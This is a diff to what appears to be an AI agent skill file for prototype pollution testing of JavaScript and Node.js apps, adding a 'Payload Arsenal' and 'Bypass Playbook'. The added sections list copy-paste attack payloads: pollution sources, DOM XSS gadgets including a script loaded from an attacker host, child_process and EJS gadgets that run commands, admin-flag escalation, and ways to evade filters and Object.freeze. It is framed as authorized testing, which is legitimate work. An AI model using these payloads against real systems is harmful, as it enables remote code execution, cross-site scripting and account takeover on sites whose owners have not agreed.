@@ -1,7 +1,7 @@
 ---
 name: godmode-prototype-pollution
-description: "JavaScript prototype pollution for authorized web and API testing: client-side (DOM) and server-side (Node.js) pollution via __proto__, constructor.prototype, and JSON merge/clone/path-set sinks. Covers source discovery (query/hash/JSON body), Object.prototype gadget hunting, and impact chains — PP→DOM XSS, PP→server-side RCE (child_process spawn options, require cache, EJS/Pug/Handlebars template gadgets, NODE_OPTIONS), PP→privilege escalation, and PP→SQLi/command-arg injection. Tooling: Burp DOM Invader, server-side-prototype-pollution scanner, ppmap, ppfuzz, and manual gadget probing. Load when you see object merges, lodash/merge/set, Object.assign-recursive, config/JSON import, or query-string parsers (qs) reaching object keys."
-version: "1.0.0"
+description: "JavaScript prototype pollution for authorized web and API testing: client-side (DOM) and server-side (Node.js) pollution via __proto__, constructor.prototype, and JSON merge/clone/path-set sinks. Covers source discovery (query/hash/JSON body), Object.prototype gadget hunting, and impact chains — PP→DOM XSS, PP→server-side RCE (child_process spawn options, require cache, EJS/Pug/Handlebars template gadgets, NODE_OPTIONS), PP→privilege escalation, and PP→SQLi/command-arg injection. Tooling: Burp DOM Invader, server-side-prototype-pollution scanner, ppmap, ppfuzz, and manual gadget probing. Includes a copy-paste Payload Arsenal (arsenal.md) of source + client/server gadget chains and a Bypass Playbook (bypasses.md). Load when you see object merges, lodash/merge/set, Object.assign-recursive, config/JSON import, or query-string parsers (qs) reaching object keys."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API (JavaScript / Node.js)"
@@ -80,6 +80,17 @@ sources:
   - title: "BlackFan — client-side prototype pollution gadgets"
     url: "https://github.com/BlackFan/client-side-prototype-pollution"
     kind: research
+  - title: "NVD — CVE-2025-25015 (Kibana prototype pollution via crafted file upload → code execution, CVSS 9.9)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-25015"
+    date: "2025-03"
+    kind: cve
+  - title: "Cornelissen et al. — Dasty: dynamic taint tracking for server-side prototype pollution gadgets (USENIX Security 2024)"
+    url: "https://www.usenix.org/conference/usenixsecurity24/presentation/cornelissen"
+    date: "2024-08"
+    kind: research
+  - title: "PortSwigger — Prototype pollution gadget scanning / DOM Invader server-side mode"
+    url: "https://portswigger.net/burp/documentation/desktop/tools/dom-invader/prototype-pollution"
+    kind: tool
 ---
 
 # Prototype Pollution — Offensive Testing Methodology
@@ -225,6 +236,70 @@ These work when application code reads a property it assumes is absent/false for
 
 ---
 
+## Payload Arsenal
+
+Curated source + gadget set below. The **exhaustive arsenal** — every source vector form, the full client-side gadget catalog (jQuery/sanitizers/loaders/analytics), the full server-side gadget set (child_process, EJS/Pug/Handlebars/Lodash templates, `require`, `NODE_OPTIONS`, flags), and the detection-oracle list — is in [`arsenal.md`](arsenal.md).
+
+### Source injection (try every vector; parsers differ)
+
+```text
+# Query string (qs/express extended mode builds nested objects)
+?__proto__[probe]=polluted          ?__proto__.probe=polluted
+?constructor[prototype][probe]=polluted
+# JSON body (server-side)
+{"__proto__":{"probe":"polluted"}}
+{"constructor":{"prototype":{"probe":"polluted"}}}
+{"a":{"__proto__":{"probe":"polluted"}}}      # recursive-wrapper some mergers still walk
+# URL fragment (client-only, never leaves the browser — stealthy, skips server WAF)
+#__proto__[probe]=polluted
+```
+
+### Confirm pollution (canary read)
+
+```javascript
+// client — read off a FRESH unrelated object, not the one you injected into
+Object.prototype.probe     // "polluted" == confirmed
+({}).probe                 // "polluted"
+```
+```text
+# server black-box oracles
+{"__proto__":{"json spaces":10}}   # Express: JSON responses suddenly gain indentation (strongest oracle)
+{"__proto__":{"status":510}}       # some stacks reflect a polluted status into the response
+{"__proto__":{"canary":"ppcanary"}}# look for ppcanary appearing on unrelated response objects
+```
+
+### Client PP → DOM XSS gadgets (library-dependent)
+
+```text
+?__proto__[src]=data:,alert(document.domain)         # script-src loader gadget
+?__proto__[hitCallback]=alert(document.domain)       # Google Analytics gadget
+?__proto__[sanitize]=false                           # disable a sanitizer, then land HTML
+?__proto__[allowedTags][0]=script                    # widen a sanitizer allow-list (DOMPurify-style configs)
+?__proto__[url]=//attacker/x.js  ?__proto__[baseURL]=//attacker
+```
+
+### Server PP → RCE gadgets (confirm with OAST before any real command)
+
+```text
+# child_process spawn options (Silent Spring class)
+{"__proto__":{"shell":"node","argv0":"console.log(require('child_process').execSync('id')+'')//"}}
+{"__proto__":{"execArgv":["--eval=require('child_process').execSync('nslookup <id>.oast.site')"]}}
+{"__proto__":{"NODE_OPTIONS":"--require /proc/self/environ"}}
+# EJS template compile-option gadget
+{"__proto__":{"outputFunctionName":"x;process.mainModule.require('child_process').execSync('nslookup <id>.oast.site');//"}}
+# Pug / Handlebars / Lodash template have analogous compile-time option gadgets (see arsenal.md)
+```
+
+### Server PP → auth / logic gadgets
+
+```text
+{"__proto__":{"isAdmin":true}}   {"__proto__":{"role":"admin"}}   {"__proto__":{"authenticated":true}}
+```
+
+Full per-library gadget tables, versions, and the reasoning for each live in [`arsenal.md`](arsenal.md).
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Verify every CVE against NVD / the package advisory before citing it.
@@ -232,26 +307,31 @@ Verify every CVE against NVD / the package advisory before citing it.
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
 | 2023-08 | **Silent Spring PP→RCE** — 8 exploitable RCEs + 11 universal Node runtime gadgets (child_process options, require); methodology for finding server-side sources via oracles | Node.js apps (NPM CLI, Parse Server, Rocket.Chat affected) | USENIX Security '23 — the canonical server-side PP→RCE research |
-| 2024-07 | **GHunter universal runtime gadgets** — gadgets in the Node.js runtime itself, affecting any app on that runtime; flagged CVE-2023-31414 from an incorrect prior fix | Node.js runtime | arXiv 2407.10812 |
+| 2025-03 | **CVE-2025-25015** — prototype pollution in Kibana reachable via a **crafted file upload** + crafted HTTP requests → code execution; exploitable by the low-priv Viewer role | Kibana 8.15.0–<8.17.1 (fixed 8.17.3 line) | NVD, CVSS 9.9 — a real-world PP→RCE in a mainstream product; cross-ref `godmode-file-upload` |
+| 2024-08 | **Dasty** — dynamic taint tracking that auto-builds server-side PP→ACE PoCs; produced working exploits for ~49 npm packages (incl. `ejs`, `nodemailer`, `workerpool`) | server-side Node apps using vulnerable merges/templates | USENIX Security '24 (Cornelissen et al.) — the automated successor to manual gadget hunting |
+| 2024-07 | **GHunter universal runtime gadgets** — gadgets in the Node.js runtime itself, affecting any app on that runtime; 301 Node / 418 Deno gadget candidates; flagged CVE-2023-31414 from an incorrect prior fix | Node.js / Deno runtime | arXiv 2407.10812 |
 | 2023-07 | **CVE-2023-26136** — prototype pollution in `tough-cookie` <4.1.3 (CookieJar with `rejectPublicSuffixes` disabled); fix uses `Object.create(null)` | apps bundling tough-cookie <4.1.3 | NVD / Snyk — common transitive dependency |
 | ongoing | **`json spaces` server oracle** — pollute Express's JSON indent to confirm blind server-side PP via response whitespace | Express apps | PortSwigger server-side PP methodology |
 | ongoing | **Fragment-only client PP** — deliver via `#__proto__[...]` so payload never reaches the server (bypasses server-side filters, stealthier) | SPA/DOM apps | PortSwigger / DOM Invader |
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+Each trick ties to the sanitizer it defeats. The fuller set (parser-specific quirks, Unicode/encoding variants, and defence-specific routes for `Object.freeze`/`--disable-proto`/null-prototype maps) is in [`bypasses.md`](bypasses.md).
+
+| Defence in the way | Bypass |
+|---|---|
+| Blocks/strips the literal `__proto__` key | Traverse via `constructor.prototype`: `constructor[prototype][x]=y` / `{"constructor":{"prototype":{"x":"y"}}}` |
+| Single-pass key removal | `__pro__proto__to__[x]=y` — removing one `__proto__` leaves a valid one |
+| Blocks bracket notation | Try dot: `?__proto__.x=y` (and vice-versa — parsers differ) |
+| Blocks the ASCII key | URL-encode underscores `?%5f%5fproto%5f%5f[x]=y`; unicode-escape in JSON `"\u005f\u005fproto\u005f\u005f"` |
+| Recursive sanitizer only checks top level | Wrap one level deep: `{"a":{"__proto__":{"x":"y"}}}` — some mergers still walk in |
+| Server-side WAF on the body | Deliver client-side via fragment `#__proto__[x]=y` — never reaches the server |
+| `Object.freeze(Object.prototype)` | Target `constructor.prototype` of a *different* built-in that isn't frozen (`Array`, `Function`), or a gadget reading an own-property default; freeze alone is incomplete |
 
 ```text
-# If "__proto__" (the literal key) is blocked/stripped, traverse via constructor:
-constructor[prototype][x]=y      {"constructor":{"prototype":{"x":"y"}}}
-# Bracket vs dot notation — try both; parsers differ:
-?__proto__[x]=y        ?__proto__.x=y
-# Encoding the key:
-?__pro__proto__to__[x]=y   # if a naive single-pass filter removes "__proto__" once
-?%5f%5fproto%5f%5f[x]=y     # URL-encode underscores
-# Nested wrapper some mergers still walk:
-{"a":{"__proto__":{"x":"y"}}}
-# Deliver client-side via fragment to skip server WAF entirely:  #__proto__[x]=y
+# Quick decision: __proto__ blocked?  -> constructor[prototype]  -> __pro__proto__to__  -> encoded key -> fragment
 ```
 
 Filters that only block the exact `__proto__` key routinely miss `constructor.prototype` and recursive-wrapper forms. Validate against observed behavior.
@@ -310,3 +390,5 @@ Filters that only block the exact `__proto__` key routinely miss `constructor.pr
 - Olivier Arteau — Prototype pollution attack (NorthSec 2018) — https://github.com/HoLyVieR/prototype-pollution-nsec18
 - CVE-2023-26136 (tough-cookie) — https://nvd.nist.gov/vuln/detail/CVE-2023-26136
 - BlackFan — client-side PP gadgets — https://github.com/BlackFan/client-side-prototype-pollution ; PayloadsAllTheThings — https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Prototype%20Pollution ; HackTricks — https://book.hacktricks.xyz/pentesting-web/deserialization/nodejs-proto-prototype-pollution
+- Dasty — USENIX Security 2024 — https://www.usenix.org/conference/usenixsecurity24/presentation/cornelissen ; CVE-2025-25015 (Kibana PP→RCE) — https://nvd.nist.gov/vuln/detail/CVE-2025-25015
+- Companion files in this skill folder: [`arsenal.md`](arsenal.md) (full source + gadget set), [`bypasses.md`](bypasses.md) (full bypass set).
